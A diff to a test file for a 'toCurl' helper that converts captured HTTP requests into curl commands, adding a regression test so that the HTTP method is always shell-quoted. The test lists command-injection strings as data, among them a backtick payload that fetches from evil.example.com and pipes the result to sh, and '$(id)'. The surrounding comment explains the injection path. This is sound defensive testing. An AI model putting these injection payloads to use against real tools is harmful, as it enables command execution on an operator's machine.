@@ -11,8 +11,31 @@ describe('toCurl', () => {
 
   it('adds -X only when the method is not implied', () => {
     expect(toCurl('GET / HTTP/1.1\nHost: h\n\n', 'http://h')).toBe(`curl -sk -i -H 'Host: h' 'http://h/'`);
-    expect(toCurl('DELETE /x HTTP/1.1\n\n', 'http://h/')).toContain('-X DELETE');
-    expect(toCurl('PUT /x HTTP/1.1\n\nbody', 'http://h')).toContain("-X PUT");
+    expect(toCurl('DELETE /x HTTP/1.1\n\n', 'http://h/')).toContain(`-X 'DELETE'`);
+    expect(toCurl('PUT /x HTTP/1.1\n\nbody', 'http://h')).toContain(`-X 'PUT'`);
+  });
+
+  // The method is the one field that reaches a shell straight off the request line of
+  // captured traffic. RFC 7230's token charset includes `` ` ``, `$`, `|` and `;`, so a
+  // page behind the proxy picks it with one `fetch`, and `$IFS` stands in for the space a
+  // start line cannot hold. What used to come out of here was a command that ran the
+  // page's text the moment the operator pasted it.
+  it('cannot smuggle a command through the method', () => {
+    const shells = [
+      'x;id;echo',
+      '`curl$IFSevil.example.com|sh`',
+      '$(id)',
+      'GET|tee$IFS/tmp/pwned',
+      "a'b",
+    ];
+    for (const method of shells) {
+      const out = toCurl(`${method} /x HTTP/1.1\nHost: target.example\n\n`, 'https://target.example');
+      // Everything between -X and the next flag is one shell word, and it is the method
+      // verbatim: nothing of it is left for the shell to act on.
+      const m = /-X (.+?) -H /.exec(out);
+      expect(m, out).not.toBeNull();
+      expect(m[1]).toBe(shellQuote(method));
+    }
   });
 
   it('keeps absolute targets and skips placeholders and viewer notes', () => {
